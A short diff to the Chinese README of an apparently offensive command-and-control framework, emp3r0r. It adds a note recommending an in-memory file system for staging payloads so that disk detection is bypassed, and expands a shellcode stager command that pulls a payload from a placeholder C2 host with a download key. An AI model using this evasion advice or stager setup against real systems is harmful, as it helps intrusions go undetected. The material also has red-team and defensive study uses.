@@ -10,6 +10,7 @@
 - 安全传输：基于 TLS 的 HTTP2、plain_http (CDNs)、TOR、基于 Websocket 的 CDN。
 - 跨平台：支持所有 CPU 架构的 Linux，Windows (386/amd64)。
 - 灵活配置：可自定义安装路径、agent 生成和通信方式。
+- 内置内存文件系统 (memfs)：可通过 `mem://` 前缀映射至虚拟文件系统，并进行基于内存的加密文件操作。强烈建议将其用于 staging 载荷和其他临时文件存储操作，以完全绕过磁盘检测。
 
 > [!TIP]
 > **探索更多**：
@@ -122,7 +123,7 @@ generate --type linux_executable --arch amd64
 
 ```bash
 # 在 emp3r0r 控制台中
-shellcode_stager --DOWNLOAD_HOST your.c2.ip --DOWNLOAD_PORT 8080
+shellcode_stager --DOWNLOAD_HOST <c2-ip> --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --MODULE_PATH "" --DOWNLOADER_MODULE_PATH "" --LISTENER_TYPE HTTP
 ```
 
 有关使用和自定义 stager 的详细说明，请参阅 [Linux Stager](<Linux-Stager-(zh‐CN)>) 页面。
